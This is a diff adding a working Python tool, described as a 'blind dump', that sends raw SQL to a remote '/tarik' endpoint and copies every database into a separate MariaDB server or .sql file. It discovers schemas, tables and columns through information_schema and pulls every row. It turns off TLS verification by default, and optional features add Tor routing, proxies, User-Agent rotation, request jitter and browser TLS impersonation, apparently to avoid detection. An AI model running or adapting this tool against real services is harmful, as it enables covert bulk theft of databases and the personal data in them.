@@ -1,0 +1,484 @@
+#!/usr/bin/env python3
+"""
+DUMPSTER — hit endpoint /tarik & blind dump.
+
+Bisa jalan DENGAN atau TANPA layer security:
+  - tanpa  : koneksi langsung, header minimal (default).
+  - dengan : pakai modul `security.py` (proxy + UA rotation + jitter) lewat
+             flag --secure (atau otomatis bila --proxy/--jitter diberikan).
+
+Mulai dari nol: tidak tahu ada database/tabel/kolom apa pun. Semua ditemukan
+lewat query `information_schema` ke endpoint, lalu tiap tabel di-SELECT dan
+dirakit jadi INSERT. Karena endpoint sudah meng-convert tipe ke JSON, literal
+SQL direkonstruksi memakai DATA_TYPE kolom hasil discovery.
+
+Tujuan tulis: MariaDB destination (DEST_DB_* di .env) — default — atau file
+.sql (--out). Konfigurasi endpoint via .env: TARIK_ENDPOINT/KUNCI/VERIFY.
+
+Contoh:
+    python3 blind_dump_http.py --list                      # tanpa security
+    python3 blind_dump_http.py --db seed_random_db          # -> MariaDB tujuan
+    python3 blind_dump_http.py --secure --db seed_random_db # pakai layer security
+    python3 blind_dump_http.py --proxy socks5h://127.0.0.1:9050 --jitter 0.3,1.5
+    python3 blind_dump_http.py --secure --anon-selftest     # intip konfig security
+"""
+
+import argparse
+import json
+import os
+import ssl
+import sys
+import datetime
+import urllib.request
+import urllib.error
+
+
+def load_dotenv():
+    """Loader .env minimal (stdlib). Cari di cwd, dir script, lalu parent-nya."""
+    here = os.path.dirname(os.path.abspath(__file__))
+    for path in (os.path.join(os.getcwd(), ".env"),
+                 os.path.join(here, ".env"),
+                 os.path.join(os.path.dirname(here), ".env")):
+        if not os.path.isfile(path):
+            continue
+        with open(path, encoding="utf-8") as f:
+            for line in f:
+                line = line.strip()
+                if not line or line.startswith("#") or "=" not in line:
+                    continue
+                k, v = line.split("=", 1)
+                os.environ.setdefault(k.strip(), v.strip().strip('"').strip("'"))
+        return path
+    return None
+
+
+def load_security_module():
+    """Import modul security.py dari folder script (opsional)."""
+    sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+    import security
+    return security
+
+
+SYSTEM_SCHEMAS = {
+    "information_schema", "performance_schema", "mysql", "sys",
+}
+
+# klasifikasi DATA_TYPE (dari information_schema.columns.DATA_TYPE)
+NUMERIC_TYPES = {
+    "int", "bigint", "smallint", "tinyint", "mediumint",
+    "decimal", "float", "double", "year", "bool", "boolean",
+}
+BINARY_TYPES = {
+    "binary", "varbinary", "blob", "tinyblob", "mediumblob",
+    "longblob", "bit", "geometry", "point", "linestring", "polygon",
+}
+DATETIME_TYPES = {"datetime", "timestamp"}
+
+
+# ---------------------------------------------------------------------------
+# Klien endpoint — transport. Memakai SecurityLayer bila diberikan, kalau None
+# jalan polos (opener langsung + header minimal).
+# ---------------------------------------------------------------------------
+def plain_opener(verify=False):
+    ctx = (ssl.create_default_context() if verify
+           else ssl._create_unverified_context())
+    return urllib.request.build_opener(
+        urllib.request.ProxyHandler({}),
+        urllib.request.HTTPSHandler(context=ctx))
+
+
+class Tarik:
+    def __init__(self, endpoint, kunci="direct", verify=False, timeout=60,
+                 security=None):
+        self.url = endpoint
+        self.kunci = kunci
+        self.timeout = timeout
+        self.security = security
+        # security present -> session-nya (urllib/curl_cffi); kalau tidak,
+        # transport polos langsung.
+        if security:
+            self.session = security.make_session(verify)
+        else:
+            self.session = None
+            self.opener = plain_opener(verify)
+
+    def query(self, sql):
+        """Kirim SQL, kembalikan hasil JSON (list untuk SELECT)."""
+        payload = json.dumps({"kunci": self.kunci, "sql": sql}).encode("utf-8")
+
+        if self.security:
+            slept = self.security.wait()                 # jitter
+            headers = self.security.headers()            # UA/header sesuai mode
+            headers["Content-Type"] = "application/json"
+            self.security.count += 1
+            if self.security.debug:
+                ua = headers.get("User-Agent", "(curl_cffi)")
+                sys.stderr.write(
+                    f"[req#{self.security.count}] sleep={slept:.3f}s "
+                    f"via={self.session.kind} ua=\"{ua[:40]}\"\n")
+            status, text = self.session.request(
+                "POST", self.url, data=payload, headers=headers,
+                timeout=self.timeout)
+            if status >= 400:
+                try:
+                    detail = json.loads(text).get("detail", text)
+                except Exception:
+                    detail = text
+                raise RuntimeError(f"endpoint error [{status}] pada SQL:\n"
+                                   f"  {sql}\n  -> {detail}")
+            return json.loads(text)
+
+        # --- tanpa security: urllib langsung ---
+        headers = {"Content-Type": "application/json"}
+        req = urllib.request.Request(
+            self.url, data=payload, headers=headers, method="POST")
+        try:
+            with self.opener.open(req, timeout=self.timeout) as resp:
+                return json.loads(resp.read().decode("utf-8"))
+        except urllib.error.HTTPError as e:
+            body = e.read().decode("utf-8", "replace")
+            try:
+                detail = json.loads(body).get("detail", body)
+            except Exception:
+                detail = body
+            raise RuntimeError(f"endpoint error [{e.code}] pada SQL:\n"
+                               f"  {sql}\n  -> {detail}")
+
+
+# ---------------------------------------------------------------------------
+# Util SQL
+# ---------------------------------------------------------------------------
+def sql_lit(s):
+    """Literal string untuk dipakai di dalam WHERE discovery."""
+    return "'" + str(s).replace("\\", "\\\\").replace("'", "''") + "'"
+
+
+def quote_val(s):
+    """Quote+escape nilai string jadi literal SQL untuk INSERT."""
+    s = (str(s).replace("\\", "\\\\")
+               .replace("'", "\\'")
+               .replace("\n", "\\n")
+               .replace("\r", "\\r")
+               .replace("\x00", "\\0")
+               .replace("\x1a", "\\Z"))
+    return "'" + s + "'"
+
+
+def fmt_value(val, data_type):
+    """Rekonstruksi literal SQL dari nilai JSON + tipe kolom."""
+    if val is None:
+        return "NULL"
+
+    dt = (data_type or "").lower()
+
+    if dt in BINARY_TYPES:
+        s = str(val)
+        # endpoint mengirim "0x" + hex; "0x" kosong tak valid
+        return s if s not in ("0x", "") else "''"
+
+    if dt in NUMERIC_TYPES:
+        if isinstance(val, bool):
+            return "1" if val else "0"
+        return str(val)
+
+    if dt in DATETIME_TYPES:
+        # datetime di-ISO-kan jadi "YYYY-MM-DDTHH:MM:SS" -> ganti T jadi spasi
+        return quote_val(str(val).replace("T", " "))
+
+    # date, time, char, varchar, text, enum, set, json, dll -> string
+    return quote_val(str(val))
+
+
+# ---------------------------------------------------------------------------
+# Discovery (semua lewat information_schema, fully-qualified)
+# ---------------------------------------------------------------------------
+def discover_databases(t, include_system=False):
+    rows = t.query("SELECT schema_name AS s FROM information_schema.schemata "
+                   "ORDER BY schema_name")
+    dbs = [r["s"] for r in rows]
+    if not include_system:
+        dbs = [d for d in dbs if d not in SYSTEM_SCHEMAS]
+    return dbs
+
+
+def discover_tables(t, db):
+    rows = t.query(
+        "SELECT table_name AS n, table_type AS tt "
+        "FROM information_schema.tables "
+        f"WHERE table_schema = {sql_lit(db)} "
+        "ORDER BY FIELD(table_type,'BASE TABLE','VIEW'), table_name")
+    return [(r["n"], r["tt"]) for r in rows]
+
+
+def discover_columns(t, db, table):
+    rows = t.query(
+        "SELECT column_name AS n, data_type AS d "
+        "FROM information_schema.columns "
+        f"WHERE table_schema = {sql_lit(db)} AND table_name = {sql_lit(table)} "
+        "ORDER BY ordinal_position")
+    return [(r["n"], r["d"]) for r in rows]
+
+
+def discover_pk(t, db, table):
+    rows = t.query(
+        "SELECT column_name AS n FROM information_schema.statistics "
+        f"WHERE table_schema = {sql_lit(db)} AND table_name = {sql_lit(table)} "
+        "AND index_name = 'PRIMARY' ORDER BY seq_in_index")
+    return [r["n"] for r in rows]
+
+
+def get_create(t, db, table, is_view):
+    kind = "VIEW" if is_view else "TABLE"
+    rows = t.query(f"SHOW CREATE {kind} `{db}`.`{table}`")
+    row = rows[0]
+    # kunci hasil SHOW CREATE: "Create Table" / "Create View"
+    stmt = None
+    for k in ("Create Table", "Create View", "Create View "):
+        if k in row:
+            stmt = row[k]
+            break
+    if stmt is None:  # fallback: value string terpanjang
+        stmt = max((v for v in row.values() if isinstance(v, str)), key=len)
+
+    # Strip qualifier db sumber agar objek mendarat di db tujuan saat remap
+    # (mis. VIEW `seed_random_db`.`latest` -> VIEW `latest`). Seperti mysqldump.
+    return stmt.replace(f"`{db}`.", "")
+
+
+def table_count(t, db, table):
+    rows = t.query(f"SELECT COUNT(*) AS c FROM `{db}`.`{table}`")
+    return rows[0]["c"]
+
+
+# ---------------------------------------------------------------------------
+# Dump data (paginasi via LIMIT/OFFSET)
+# ---------------------------------------------------------------------------
+def dump_table_data(t, db, table, columns, sink, batch=500):
+    col_names = [c[0] for c in columns]
+    col_types = {c[0]: c[1] for c in columns}
+    col_list = ", ".join(f"`{c}`" for c in col_names)
+
+    pk = discover_pk(t, db, table)
+    order = ", ".join(f"`{c}`" for c in pk) if pk else "1"
+
+    total = 0
+    offset = 0
+    while True:
+        rows = t.query(
+            f"SELECT {col_list} FROM `{db}`.`{table}` "
+            f"ORDER BY {order} LIMIT {batch} OFFSET {offset}")
+        if not rows:
+            break
+
+        values = []
+        for r in rows:
+            vals = ", ".join(fmt_value(r[c], col_types[c]) for c in col_names)
+            values.append(f"({vals})")
+
+        sink.execute(f"INSERT INTO `{table}` ({col_list}) VALUES\n"
+                     + ",\n".join(values))
+
+        total += len(rows)
+        offset += len(rows)
+        if len(rows) < batch:
+            break
+    return total
+
+
+# ---------------------------------------------------------------------------
+# Sink — tujuan tulis hasil dump
+# ---------------------------------------------------------------------------
+class FileSink:
+    """Tulis dump sebagai teks .sql (atau stdout)."""
+    def __init__(self, path, source):
+        self.f = sys.stdout if path == "-" else open(path, "w", encoding="utf-8")
+        self.label = path
+        self.f.write("-- Blind dump via endpoint /tarik\n")
+        self.f.write(f"-- Source: {source}\n")
+        self.f.write(f"-- Generated: {datetime.datetime.now():%Y-%m-%d %H:%M:%S}\n")
+        self.f.write("SET NAMES utf8mb4;\n")
+
+    def comment(self, text):
+        self.f.write(f"\n-- {text}\n")
+
+    def execute(self, sql):
+        self.f.write(sql.rstrip().rstrip(";") + ";\n")
+
+    def finish(self):
+        if self.f is not sys.stdout:
+            self.f.close()
+        sys.stderr.write(f"\nDump selesai -> {self.label}\n")
+
+
+class MariaDBSink:
+    """Tulis dump LANGSUNG ke MariaDB tujuan (pymysql)."""
+    def __init__(self, conf, source):
+        import pymysql  # lazy: hanya dibutuhkan untuk mode tulis-ke-DB
+        self.label = f"{conf['user']}@{conf['host']}:{conf['port']}"
+        self.conn = pymysql.connect(autocommit=True, **conf)
+        self.cur = self.conn.cursor()
+
+    def comment(self, text):
+        pass
+
+    def execute(self, sql):
+        self.cur.execute(sql)
+
+    def finish(self):
+        self.cur.close()
+        self.conn.close()
+        sys.stderr.write(f"\nDump selesai -> MariaDB {self.label}\n")
+
+
+# ---------------------------------------------------------------------------
+# Main
+# ---------------------------------------------------------------------------
+def main():
+    load_dotenv()
+
+    ap = argparse.ArgumentParser(
+        description="Dumpster: hit endpoint /tarik & blind dump "
+                    "(dengan/tanpa layer security)")
+    # --- source (endpoint) ---
+    ap.add_argument("--endpoint", default=os.environ.get("TARIK_ENDPOINT"),
+                    help="URL lengkap endpoint /tarik (default dari TARIK_ENDPOINT)")
+    ap.add_argument("--url", default=None,
+                    help="base URL (alternatif --endpoint; ditambah '/tarik')")
+    ap.add_argument("--kunci", default=os.environ.get("TARIK_KUNCI", "direct"))
+    ap.add_argument("--verify", action="store_true",
+                    default=str(os.environ.get("TARIK_VERIFY", "")).lower()
+                    in ("1", "true", "yes", "on"),
+                    help="verifikasi TLS (default dari TARIK_VERIFY)")
+    ap.add_argument("--db", default=None, help="batasi ke satu database sumber")
+    ap.add_argument("--include-system", action="store_true")
+    ap.add_argument("--list", action="store_true", help="list saja, tanpa dump")
+    ap.add_argument("--no-create", action="store_true")
+    ap.add_argument("--batch", type=int, default=500)
+    # --- destination ---
+    ap.add_argument("--dest-db", default=os.environ.get("DEST_DB_NAME"),
+                    help="nama database tujuan (override; default dari DEST_DB_NAME)")
+    ap.add_argument("--out", default=None,
+                    help="kalau diisi: tulis ke file .sql ini (mis. '-' utk stdout) "
+                         "alih-alih ke MariaDB tujuan")
+    # --- layer security (opsional) ---
+    sec = ap.add_argument_group("layer security (opsional)")
+    sec.add_argument("--secure", action="store_true",
+                     help="aktifkan layer security (modul security.py)")
+    sec.add_argument("--no-secure", action="store_true",
+                     help="paksa NONAKTIF walau --proxy/--jitter diberikan")
+    sec.add_argument("--proxy", default=None,
+                     help="socks5h://host:port | socks5:// | socks4a:// | http://"
+                          " (implikasi: mengaktifkan --secure)")
+    sec.add_argument("--tor", action="store_true",
+                     help="rutekan lewat Tor (socks5h://127.0.0.1:9050); "
+                          "implikasi: --secure")
+    sec.add_argument("--tor-port", type=int, default=None,
+                     help="port SOCKS Tor (default 9050)")
+    sec.add_argument("--impersonate", default=None,
+                     help="TLS-impersonation via curl_cffi (mis. chrome124, "
+                          "edge101, safari17_0); implikasi: --secure")
+    sec.add_argument("--jitter", default=None,
+                     help="jeda acak antar request 'min,max' detik (mis. 0.3,1.5)")
+    sec.add_argument("--no-rotate-ua", action="store_true",
+                     help="matikan rotasi User-Agent")
+    sec.add_argument("--seed", type=int, default=None,
+                     help="seed RNG (UA/jitter reproducible untuk validasi)")
+    sec.add_argument("--debug", action="store_true",
+                     help="cetak UA & sleep tiap request ke stderr")
+    sec.add_argument("--anon-selftest", action="store_true",
+                     help="tampilkan konfigurasi security lalu keluar")
+    args = ap.parse_args()
+
+    # resolusi endpoint
+    endpoint = args.endpoint
+    if not endpoint and args.url:
+        endpoint = args.url.rstrip("/") + "/tarik"
+    if not endpoint:
+        endpoint = "https://localhost:8000/tarik"
+
+    # --- tentukan apakah layer security dipakai ---
+    use_secure = (args.secure or bool(args.proxy) or bool(args.jitter)
+                  or args.no_rotate_ua or args.anon_selftest
+                  or args.tor or bool(args.impersonate))
+    if args.no_secure:
+        use_secure = False
+
+    security = None
+    if use_secure:
+        seclayer = load_security_module()
+        tor_proxy = (f"socks5h://127.0.0.1:{args.tor_port}"
+                     if args.tor_port else None)
+        security = seclayer.from_env(
+            proxy=args.proxy, tor=args.tor, tor_proxy=tor_proxy,
+            impersonate=args.impersonate, jitter=args.jitter,
+            rotate_ua=not args.no_rotate_ua, seed=args.seed, debug=args.debug)
+
+    if args.anon_selftest:
+        print(security.selftest_text(endpoint))
+        return
+
+    t = Tarik(endpoint, kunci=args.kunci, verify=args.verify, security=security)
+
+    # database sumber
+    if args.db:
+        dbs = [args.db]
+    else:
+        dbs = discover_databases(t, args.include_system)
+
+    if args.list:
+        for db in dbs:
+            print(f"[{db}]")
+            for name, ttype in discover_tables(t, db):
+                cnt = table_count(t, db, name) if ttype == "BASE TABLE" else "-"
+                print(f"   {name:<40} {ttype:<12} rows={cnt}")
+        return
+
+    # pilih sink
+    if args.out is not None:
+        sink = FileSink(args.out, endpoint)
+    else:
+        dest_conf = dict(
+            host=os.environ.get("DEST_DB_HOST", "127.0.0.1"),
+            port=int(os.environ.get("DEST_DB_PORT", "3306")),
+            user=os.environ.get("DEST_DB_USER", "admin"),
+            password=os.environ.get("DEST_DB_PASS", "admin"),
+            charset="utf8mb4",
+        )
+        sink = MariaDBSink(dest_conf, endpoint)
+        sys.stderr.write(f"Source     : {endpoint}\n")
+        sys.stderr.write(f"Security   : {'AKTIF' if security else 'tidak (langsung)'}\n")
+        sys.stderr.write(f"Destination: MariaDB {sink.label}"
+                         f"{' db=' + args.dest_db if args.dest_db else ''}\n\n")
+
+    sink.execute("SET FOREIGN_KEY_CHECKS=0")
+
+    for db in dbs:
+        target = args.dest_db or db
+        sink.comment(f"Database: {db} -> {target}")
+        sink.execute(f"CREATE DATABASE IF NOT EXISTS `{target}` "
+                     f"DEFAULT CHARACTER SET utf8mb4")
+        sink.execute(f"USE `{target}`")
+
+        tables = discover_tables(t, db)
+        for name, ttype in tables:
+            is_view = (ttype == "VIEW")
+            sink.comment(f"{ttype}: {name}")
+
+            if not args.no_create:
+                sink.execute(f"DROP {'VIEW' if is_view else 'TABLE'} "
+                             f"IF EXISTS `{name}`")
+                sink.execute(get_create(t, db, name, is_view))
+
+            if is_view:
+                continue
+
+            columns = discover_columns(t, db, name)
+            n = dump_table_data(t, db, name, columns, sink, args.batch)
+            sys.stderr.write(f"  {db}.{name}: {n} rows\n")
+
+    sink.execute("SET FOREIGN_KEY_CHECKS=1")
+    sink.finish()
+
+
+if __name__ == "__main__":
+    main()
